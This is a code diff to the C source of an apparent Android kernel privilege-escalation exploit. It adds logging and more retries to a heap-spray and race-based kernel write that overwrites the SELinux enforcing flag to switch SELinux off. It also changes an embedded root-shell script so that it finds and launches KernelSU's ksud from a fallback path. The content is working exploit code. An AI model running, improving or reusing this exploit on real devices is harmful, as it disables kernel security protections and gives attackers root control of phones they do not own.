@@ -189,6 +189,9 @@ void *consumer_thread(void *arg __attribute__((unused))) {
           }
         }
         if (sched_ret == 0) atomic_fetch_add(&consumer_success, 1);
+        pr_info("  consumer[%d] ret=%d calls=%d ok=%d\n",
+                calls_this_seq, (int)sched_ret,
+                atomic_load(&consumer_calls), atomic_load(&consumer_success));
         calls_this_seq++;
         if (calls_this_seq >= CONSUMER_MAX_CALLS) {
           atomic_store(&punch_consume_go, 0);
@@ -226,6 +229,7 @@ void run_main_route_threads(void) {
   while (!atomic_load(&route_done)) usleep(5000);
 }
 
+static int check_selinux_off(void);
 static int do_one_write(uintptr_t target, const char *desc, int mode) {
   pr_info("=== %s === target=0x%016zx mode=%d\n", desc, target, mode);
   pselect_child_node = 1;
@@ -234,8 +238,11 @@ static int do_one_write(uintptr_t target, const char *desc, int mode) {
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
   if (!page_base) { pr_error("  heap spray failed\n"); clear_pselect_write(); return 0; }
   TIMER("  heap spray done");
+  pr_info("  PI write: parent=%016zx right=%016zx left=%016zx\n",
+          fake_parent, fake_right, fake_left);
   run_main_route_threads();
   TIMER("  PI route done");
+  pr_info("  selinux=%s\n", check_selinux_off() ? "OFF!" : "on");
   clear_pselect_write();
   return 1;
 }
@@ -278,7 +285,8 @@ static void write_root_script(void) {
     "#!/system/bin/sh\n"
     "echo '[+] root shell pid='$$ 'uid='$(id -u)\n"
     "KSUD=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-    "if [ -z \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
+    "if [ -z \"$KSUD\" ]; then KSUD=/data/local/tmp/a/ksud; fi\n"
+"if [ ! -x \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
     "if grep -q kernelsu /proc/modules 2>/dev/null; then\n"
     "  echo '[+] KernelSU already loaded'\n"
     "elif [ -x \"$KSUD\" ] || [ -f \"$KSUD\" ]; then\n"
@@ -445,8 +453,8 @@ int run_exploit(int argc, char **argv) {
   if (!selinux_ok) {
     slab_drain();
     TIMER("pre-W1 drain");
-    for (int att = 1; att <= 5 && !selinux_ok; att++) {
-      pr_info("Write 1 attempt %d/5\n", att);
+    for (int att = 1; att <= 20 && !selinux_ok; att++) {
+      pr_info("Write 1 attempt %d/20\n", att);
       do_one_write(data_addr(SELINUX_ENFORCING), "W1: SELinux", 1);
       usleep(100000);
       if (check_selinux_off()) { pr_success("SELinux DISABLED\n"); selinux_ok = 1; }
